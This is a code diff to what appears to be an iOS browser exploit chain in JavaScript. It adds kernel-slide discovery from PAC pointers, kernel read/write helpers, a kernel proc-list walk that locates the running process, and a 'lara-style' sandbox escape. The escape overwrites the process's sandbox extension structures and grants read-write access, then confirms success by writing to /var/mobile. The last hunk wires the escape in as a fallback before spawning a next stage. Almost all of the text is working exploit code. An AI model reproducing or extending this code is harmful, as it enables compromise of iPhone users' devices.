@@ -13,6 +13,7 @@
     if (true) print('sbx1: ' + msg);
   }
   LOG("[DIAG] sbx1_main.js IIFE entered, ts=" + Date.now());
+  LOG("[DIAG] iOS version: " + (navigator.userAgent.match(/iPhone OS ([0-9_]+)/)?.[1] || "unknown"));
   let wc_get_cstring = function (js_str) {
     let s = js_str + "\x00";
     resolve_rope(s);
@@ -81,6 +82,14 @@
   }
   function xpac(ptr) {
     return ptr.noPAC();
+  }
+  function xpac_full(ptr) {
+    if (ptr === 0n) return 0n;
+    return 0xFFFFFFF000000000n | (ptr.noPAC() & 0xFFFFFFFFFn);
+  }
+  function xpac_kc(ptr) {
+    if (ptr === 0n) return 0n;
+    return ptr & 0x7FFFFFFFFFn;
   }
   LOG("[DIAG] calling get_shared_cache_slide()...");
   let shared_cache_slide = get_shared_cache_slide();
@@ -5739,6 +5748,82 @@
   let tb_denom = uread32(tb + 0x4n);
   let slide = get_shared_cache_slide();
   LOG(`SLIDE: ${slide.hex()}`);
+  // ===== Phase 1 IMMEDIATE: kernel slide from GPU, before scaler/MPD init =====
+  (() => { try {
+    LOG("[M5] Phase1-IMMEDIATE: starting kernel slide calculation...");
+    let pn = gpuDlsym(0xFFFFFFFFFFFFFFFEn, "proc_name");
+    LOG(`[M5] gpuDlsym(proc_name)=${pn.hex()}`);
+    if (pn == 0n) { LOG("[M5] FAIL: proc_name is NULL"); return; }
+    let pn_addr = pn.noPAC();
+    let dp = (pn_addr + 0x40n + 0x19cefn * 4096n) & ~0xFFFn;
+    LOG(`[M5] data_page=${dp.hex()}`);
+
+    // Scan PAC pointers
+    let pacs = [];
+    for (let off = 0n; off < 0x1000n && pacs.length < 20; off += 8n) {
+      let v = 0n; try { v = uread64(dp + off); } catch(e) { continue; }
+      if (v != 0n && v != 0xffffffffffffffffn && (v >> 60n) >= 0x8n) {
+        pacs.push({off, raw: xpac_full(v)});
+      }
+    }
+    LOG(`[M5] PAC pointers: ${pacs.length}`);
+    for (let p of pacs.slice(0, 5)) LOG(`[M5]   +0x${p.off.toString(16).padStart(4,'0')}: ${p.raw.hex()}`);
+
+    // gpuDlsym for slide
+    let syms = ["task_for_pid","mach_host_self","socket","connect","proc_name","proc_listpids","mach_task_self"];
+    let kc = [];
+    for (let s of syms) {
+      try { let p = gpuDlsym(0xFFFFFFFFFFFFFFFEn, s); if (p != 0n) kc.push({name:s, raw:p.noPAC()}); } catch(e) {}
+    }
+    LOG(`[M5] gpuDlsym resolved: ${kc.length} symbols`);
+    kc.sort((a,b) => a.raw < b.raw ? -1 : 1);
+    for (let k of kc) LOG(`[M5]   ${k.name}: ${k.raw.hex()}`);
+
+    // Method A: KC slide from symbol addresses
+    let kc_base = kc.length > 0 ? ((kc[0].raw - 0x1000000n) & ~0x3FFFFFFn) : 0x100000000n;
+    if (kc_base < 0x100000000n) kc_base = 0x100000000n;
+    LOG(`[M5] kc_base_est=${kc_base.hex()}`);
+    let kc_cands = [];
+    for (let ts = 0n; ts < 0x20000000n; ts += 0x4000n) {
+      let tb = kc_base + ts;
+      let ok = true;
+      for (let k of kc) { let off = k.raw - tb; if (off < 0n || off > 0x10000000n) { ok = false; break; } }
+      if (ok && kc.length > 0 && kc[0].raw - tb < 0x4000000n) kc_cands.push(ts);
+    }
+    LOG(`[M5] KC slide candidates: ${kc_cands.length}`);
+    if (kc_cands.length > 0) LOG(`[M5]   first=0x${kc_cands[0].toString(16)} last=0x${kc_cands[kc_cands.length-1].toString(16)}`);
+
+    // Method B: kernel_base directly from PAC kernel VAs (lowest VA rounded down)
+    let kva_sorted = pacs.map(p => p.raw).filter(v => v > 0xFFFFFFF000000000n && v < 0xFFFFFFF300000000n);
+    kva_sorted.sort((a, b) => a < b ? -1 : 1);
+    let pac_kb = 0n;
+    if (kva_sorted.length > 0) {
+      pac_kb = kva_sorted[0] & ~0x3FFFn;
+      LOG(`[M5] Lowest kernel VA: ${kva_sorted[0].hex()} -> pac_kb=${pac_kb.hex()}`);
+    }
+
+    // Determine kernel_base from PAC kernel VAs
+    // PAC pointers are actual kernel virtual addresses — they are the most reliable source.
+    // The KC method computes userspace shared cache offsets (gpuDlsym returns userspace addrs),
+    // NOT kernel slide, so it cannot be used to cross-validate or override PAC results.
+    let slide_found = false;
+    if (pac_kb > 0xFFFFFFF000000000n) {
+      globalThis.kernel_base_global = pac_kb;
+      slide_found = true;
+      let pac_slide = pac_kb - 0xFFFFFFF007004000n;
+      LOG(`[M5] PAC kernel_base: ${pac_kb.hex()}, slide=0x${pac_slide.toString(16)} (ref 0xFFFFFFF007004000)`);
+    }
+    if (!slide_found) {
+      LOG(`[M5] No valid PAC kernel VAs, kernel_base unavailable`);
+    }
+
+    if (slide_found) {
+      LOG(`[M5] IMMEDIATE RESULT: kernel_base=${globalThis.kernel_base_global.hex()}`);
+    } else {
+      LOG("[M5] IMMEDIATE: no slide found, keeping fallback");
+    }
+  } catch(e) { LOG(`[M5] Phase1-IMMEDIATE error: ${e.message||e}`); } })();
+  // ===== End Phase 1 IMMEDIATE =====
   function user_slide(addr) {
     return addr + slide;
   }
@@ -6140,9 +6225,305 @@
     return utsname + 256n * 4n;
   }
   let device_machine = wc_get_device_machine();
+
+  // ===== lara-style sandbox escape via GPU kernel r/w =====
+  // Based on lara/DarkSword sbx.m — walk proc→ucred→cr_label→sandbox→ext_set and patch
+  function is_kernel_addr(addr) {
+    return addr > 0xFFFFFFF000000000n;
+  }
+  function kread(addr, buf, size) {
+    for (let off = 0n; off < size; off += 8n) {
+      uwrite64(buf + off, uread64(addr + off));
+    }
+  }
+  function kwrite(addr, buf, size) {
+    for (let off = 0n; off < size; off += 8n) {
+      uwrite64(addr + off, uread64(buf + off));
+    }
+  }
+  function sbx_ucredbyproc(proc) {
+    let proc_ro = xpac(uread64(proc + 0x18n));
+    if (!is_kernel_addr(proc_ro)) { LOG("[SBX] proc_ro invalid"); return 0n; }
+    // Try known offset first (non-A18: 0x20)
+    for (let off of [0x20n, 0x28n, 0x10n, 0x18n, 0x30n, 0x38n, 0x40n]) {
+      let raw = uread64(proc_ro + off);
+      let pac = xpac(raw);
+      if (is_kernel_addr(pac)) {
+        let label = xpac(uread64(pac + 0x78n));
+        if (is_kernel_addr(label)) {
+          let sandbox = xpac(uread64(label + 0x10n));
+          if (is_kernel_addr(sandbox)) {
+            LOG(`[SBX] found ucred at proc_ro+0x${off.toString(16)} = ${pac.hex()}`);
+            return pac;
+          }
+        }
+      }
+    }
+    LOG("[SBX] ucred not found in proc_ro");
+    return 0n;
+  }
+  function sbx_patchext(ext) {
+    let da = uread64(ext + 0x40n);
+    let dl = uread64(ext + 0x48n);
+    if (is_kernel_addr(da) && dl > 0n) {
+      let buf = calloc(1n, 0x20n);
+      uwrite8(buf, 0x2fn); // '/'
+      kwrite(da, buf, 0x20n);
+    }
+    let chunk = calloc(1n, 0x20n);
+    kread(ext + 0x40n, chunk, 0x20n);
+    uwrite64(chunk + 0x08n, 1n);
+    uwrite64(chunk + 0x10n, 0xFFFFFFFFFFFFFFFFn);
+    kwrite(ext + 0x40n, chunk, 0x20n);
+  }
+  function sbx_patchchain(hdr) {
+    let n = 0;
+    for (let i = 0; i < 64 && is_kernel_addr(hdr); i++) {
+      let ext = xpac(uread64(hdr + 0x8n));
+      if (is_kernel_addr(ext)) { sbx_patchext(ext); n++; }
+      let next = uread64(hdr);
+      if (!next || !is_kernel_addr(next)) break;
+      hdr = xpac(next);
+    }
+    return n;
+  }
+  function sbx_setrwclass(hdr) {
+    let ext = xpac(uread64(hdr + 0x8n));
+    if (!is_kernel_addr(ext)) return;
+    let da = uread64(ext + 0x40n);
+    if (!is_kernel_addr(da)) return;
+    // Write "com.apple.app-sandbox.read-write" to da+32
+    let rw_cstr = get_cstring("com.apple.app-sandbox.read-write");
+    let rw_buf = gpu_fcall(GPU_CALLOC, 1n, 0x20n);
+    for (let i = 0n; i < 0x20n; i++) {
+      let b = uread8(rw_cstr + i);
+      if (b == 0n) break;
+      uwrite8(rw_buf + i, b);
+    }
+    kwrite(da + 32n, rw_buf, 0x20n);
+    // Clear da+64
+    let zeros = calloc(1n, 0x20n);
+    kwrite(da + 64n, zeros, 0x20n);
+    // Update hdr+0x10 to point to da+32
+    let hb = calloc(1n, 0x20n);
+    kread(hdr, hb, 0x20n);
+    uwrite64(hb + 0x10n, da + 32n);
+    kwrite(hdr, hb, 0x20n);
+  }
+  function sbx_escape(self_proc) {
+    if (!self_proc) {
+      LOG("[SBX] self_proc is NULL, cannot escape");
+      return false;
+    }
+    let ucred = sbx_ucredbyproc(self_proc);
+    if (!ucred) { LOG("[SBX] ucred not found"); return false; }
+    let label = xpac(uread64(ucred + 0x78n));
+    if (!is_kernel_addr(label)) { LOG("[SBX] label invalid: " + label.hex()); return false; }
+    let sandbox = xpac(uread64(label + 0x10n));
+    if (!is_kernel_addr(sandbox)) { LOG("[SBX] sandbox invalid: " + sandbox.hex()); return false; }
+    let ext_set = xpac(uread64(sandbox + 0x10n));
+    if (!is_kernel_addr(ext_set)) { LOG("[SBX] ext_set invalid: " + ext_set.hex()); return false; }
+    LOG(`[SBX] ucred=${ucred.hex()} label=${label.hex()} sandbox=${sandbox.hex()} ext_set=${ext_set.hex()}`);
+    // Patch each extension chain
+    let patched = 0;
+    for (let s = 0n; s < 16n; s++) {
+      let hdr = xpac(uread64(ext_set + s * 8n));
+      if (is_kernel_addr(hdr)) patched += sbx_patchchain(hdr);
+    }
+    LOG(`[SBX] patched ${patched} extensions`);
+    // Set rw class on each extension
+    let classed = 0;
+    for (let s = 0n; s < 16n; s++) {
+      let hdr = xpac(uread64(ext_set + s * 8n));
+      if (is_kernel_addr(hdr) && is_kernel_addr(uread64(hdr + 0x10n))) {
+        sbx_setrwclass(hdr);
+        classed++;
+      }
+    }
+    LOG(`[SBX] changed ${classed} extension classes`);
+    // Fill empty hash slots
+    let src = 0n;
+    for (let s = 0n; s < 16n && !src; s++) {
+      let h = xpac(uread64(ext_set + s * 8n));
+      if (is_kernel_addr(h)) src = h;
+    }
+    if (src) {
+      let filled = 0;
+      for (let s = 0n; s < 16n; s++) {
+        let h = uread64(ext_set + s * 8n);
+        if (!h || !is_kernel_addr(h)) { uwrite64(ext_set + s * 8n, src); filled++; }
+      }
+      LOG(`[SBX] filled ${filled} empty hash slots`);
+    }
+    // Verify: try writing a file to /var/mobile/
+    let test_path = get_cstring("/var/mobile/.sbx_test");
+    let test_fd = gpu_fcall(func_resolve("open"), test_path, 0x601n, 0x1a4n);
+    if (test_fd >= 0) {
+      gpu_fcall(func_resolve("close"), test_fd);
+      gpu_fcall(func_resolve("unlink"), test_path);
+      LOG("[SBX] ESCAPED!");
+      return true;
+    }
+    LOG("[SBX] verification failed, fd=" + test_fd);
+    return false;
+  }
+  // Find our proc by dereferencing data_page PAC pointers (kernel global variable addresses)
+  function find_our_proc() {
+    let our_pid = gpu_fcall(func_resolve("getpid"));
+    LOG(`[SBX] our pid = ${our_pid}`);
+
+    let kernel_base = globalThis.kernel_base_global || 0n;
+    if (kernel_base <= 0xFFFFFFF000000000n) {
+      LOG(`[SBX] kernel_base not available (${kernel_base.hex()})`);
+      return 0n;
+    }
+
+    // Re-derive data_page from proc_name symbol (same as M5 phase)
+    let pn = gpuDlsym(0xFFFFFFFFFFFFFFFEn, "proc_name");
+    if (pn == 0n) { LOG(`[SBX] gpuDlsym("proc_name") returned 0`); return 0n; }
+    let pn_addr = pn.noPAC();
+    let dp = (pn_addr + 0x40n + 0x19cefn * 4096n) & ~0xFFFn;
+    LOG(`[SBX] data_page = ${dp.hex()}, kernel_base = ${kernel_base.hex()}`);
+    LOG(`[SBX] pn_addr = ${pn_addr.hex()}, pn_raw = ${pn.hex()}`);
+    LOG(`[SBX] === find_our_proc v3 ===`);
+
+    // Scan data_page for PAC kernel pointers (userspace read, safe)
+    // These are kernel __DATA_CONST global variable addresses (kernproc, allproc, etc.)
+    // Dereference each one with GPU kernel read and check if it points to a valid proc
+    let kernproc_addr = 0n;
+    let proc0 = 0n;
+    let pac_count = 0;
+    let text_deref_ok = 0;
+    let text_deref_fail = 0;
+    let kc_skipped = 0;
+    let pac_diag = [];   // collect per-pointer diagnostics, log after loop
+    for (let off = 0n; off < 0x1000n; off += 8n) {
+      let raw;
+      try { raw = uread64(dp + off); } catch(e) { continue; }
+      if (raw == 0n || raw == 0xffffffffffffffffn) continue;
+      if ((raw >> 60n) < 0x8n) continue;
+      let kern_va = xpac_full(raw);
+      pac_count++;
+
+      let offset_from_kb = kern_va - kernel_base;
+      // Sanity: kernel VA must be within 16MB of kernel_base
+      if (kern_va < kernel_base || offset_from_kb > 0x1000000n) {
+        pac_diag.push(`+0x${off.toString(16)}: raw=${raw.hex()} KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} SKIP(out_of_range)`);
+        kc_skipped++;
+        continue;
+      }
+      if (kern_va & 0x7n) {
+        pac_diag.push(`+0x${off.toString(16)}: raw=${raw.hex()} KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} SKIP(misaligned)`);
+        continue;
+      }
+
+      // All kernel VA candidates: try dereferencing via GPU (GPU can read kernel data)
+      // This includes __TEXT-range pointers — they might be kernel global variable addresses
+      // that happen to be at offsets within __TEXT (e.g. __DATA_CONST at small offsets)
+      // The original code skipped __TEXT range entirely; now we try dereferencing.
+      let val;
+      try {
+        val = uread64(kern_va);
+        text_deref_ok++;
+        pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} derefOK val=0x${val.toString(16)}`);
+      } catch(e) {
+        text_deref_fail++;
+        pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} off=0x${offset_from_kb.toString(16)} derefFAIL`);
+        continue;
+      }
+
+      if ((val >> 60n) < 0x8n) continue;
+      let maybe_proc = xpac_full(val);
+      if (!is_kernel_addr(maybe_proc)) continue;
+      if (maybe_proc & 0x7n) continue;
+
+      pac_diag.push(`+0x${off.toString(16)}: KVa=${kern_va.hex()} -> proc?=${maybe_proc.hex()}`);
+
+      let pid;
+      try { pid = uread32(maybe_proc + 0x60n); } catch(e) { continue; }
+
+      if (pid == 0n) {
+        let comm = "";
+        try {
+          for (let ci = 0n; ci < 7n; ci++) {
+            let c = uread8(maybe_proc + 0x268n + ci);
+            if (!c) break;
+            comm += String.fromCharCode(c);
+          }
+        } catch(e) {}
+        if (comm == "kernel") {
+          kernproc_addr = kern_va;
+          proc0 = maybe_proc;
+          pac_diag.push(`>>> FOUND kernproc at ${kern_va.hex()}, proc0=${proc0.hex()}`);
+          break;
+        }
+      }
+    }
+    // Flush all diagnostics in a single LOG call
+    LOG(`[SBX] data_page scan: ${pac_count} PAC ptrs, ${text_deref_ok} derefOK, ${text_deref_fail} derefFAIL, ${kc_skipped} out_of_range`);
+    for (let d of pac_diag) LOG(`[SBX]   ${d}`);
+
+    if (proc0 == 0n) {
+      LOG(`[SBX] kernproc not found via data_page PAC pointers`);
+      // Fallback: try scanning a wider range — multiple data pages around proc_name
+      LOG(`[SBX] trying fallback: scan 4 data pages around proc_name...`);
+      for (let page_off = -4096n; page_off <= 4096n; page_off += 4096n) {
+        let dp2 = (dp + page_off) & ~0xFFFn;
+        if (dp2 == dp) continue;
+        for (let off = 0n; off < 0x1000n; off += 8n) {
+          let raw;
+          try { raw = uread64(dp2 + off); } catch(e) { continue; }
+          if (raw == 0n || raw == 0xffffffffffffffffn) continue;
+          if ((raw >> 60n) < 0x8n) continue;
+          let kv = xpac_full(raw);
+          if (kv < kernel_base || kv - kernel_base > 0x1000000n) continue;
+          if (kv & 0x7n) continue;
+          let v;
+          try { v = uread64(kv); } catch(e) { continue; }
+          if ((v >> 60n) < 0x8n) continue;
+          let mp = xpac_full(v);
+          if (!is_kernel_addr(mp)) continue;
+          let pid;
+          try { pid = uread32(mp + 0x60n); } catch(e) { continue; }
+          if (pid == 0n) {
+            let comm = "";
+            try { for (let ci = 0n; ci < 7n; ci++) { let c = uread8(mp + 0x268n + ci); if (!c) break; comm += String.fromCharCode(c); } } catch(e) {}
+            if (comm == "kernel") { proc0 = mp; kernproc_addr = kv; LOG(`[SBX] kernproc found in fallback page ${dp2.hex()}`); break; }
+          }
+        }
+        if (proc0 != 0n) break;
+      }
+    }
+
+    if (proc0 == 0n) {
+      LOG(`[SBX] kernproc not found in any page, returning 0`);
+      return 0n;
+    }
+
+    // Walk proc list from proc0 (PID=0) to find our proc
+    let proc = proc0;
+    for (let i = 0; i < 4096 && is_kernel_addr(proc); i++) {
+      let pid = uread32(proc + 0x60n);
+      if (pid == our_pid) {
+        LOG(`[SBX] found our proc at ${proc.hex()} (pid=${pid})`);
+        return proc;
+      }
+      let next = uread64(proc);
+      if (!next || !is_kernel_addr(xpac_full(next))) break;
+      proc = xpac_full(next);
+    }
+
+    LOG(`[SBX] our proc (pid=${our_pid}) not found in proc list`);
+    return 0n;
+  }
+
   function sbx1sbx1() {
     let kr = KERN_SUCCESS;
     LOG("Sbx1 starting...");
+    // Log device info for version verification
+    let _dev_str = "";
+    for (let _di = 0n; _di < 32n; _di++) { let _dc = wc_uread64(device_machine + _di); if (_dc == 0n) break; _dev_str += String.fromCharCode(Number(_dc & 0xFFn)); }
+    LOG("[DIAG] device: " + _dev_str + " iOS: " + (navigator.userAgent.match(/iPhone OS ([0-9_]+)/)?.[1] || "unknown"));
     if (wc_strstr(device_machine, wc_get_cstring("iPhone11,")) != 0n) {
       is_a12_devices = true;
       LOG("Running on A12 Devices");
@@ -6153,6 +6534,10 @@
     let surface = create_iosurface(surface_size);
     let spray_memory_object = setup_guess_address(surface);
     let sbx1sbx1_ctx = sbx1sbx1_exp(SBX1SBX1_EXP_SIZE);
+    if (sbx1sbx1_ctx === undefined) {
+      LOG("[!] sbx1sbx1_exp failed to create writable EXP memory, aborting sbx1sbx1()");
+      return false;
+    }
     LOG(`connection: ${sbx1sbx1_ctx.connection.hex()}`);
     LOG(`source_surface: ${sbx1sbx1_ctx.source_surface.hex()}`);
     LOG(`source_surface_address: ${sbx1sbx1_ctx.source_surface_address.hex()}`);
@@ -7562,6 +7947,26 @@
       LOG("[DIAG] main flow: spawn_pe() returned normally");
     } catch(e) {
       LOG("[DIAG] main flow: spawn_pe() threw: " + e);
+    }
+  } else {
+    // XPC OOL race failed — try lara-style GPU sandbox escape instead
+    LOG("[SBX] XPC OOL race failed, attempting lara-style GPU sandbox escape...");
+    let our_proc = find_our_proc();
+    if (is_kernel_addr(our_proc)) {
+      let sbx_ok = sbx_escape(our_proc);
+      if (sbx_ok) {
+        LOG("[SBX] sandbox escape succeeded via GPU r/w, proceeding to spawn_pe()");
+        try {
+          spawn_pe();
+          LOG("[DIAG] spawn_pe() returned normally after SBX escape");
+        } catch(e) {
+          LOG("[DIAG] spawn_pe() threw after SBX escape: " + e);
+        }
+      } else {
+        LOG("[SBX] sandbox escape failed");
+      }
+    } else {
+      LOG("[SBX] could not find our proc, cannot attempt GPU sandbox escape");
     }
   }
   LOG("[DIAG] main flow: about to cancel remaker_connection");
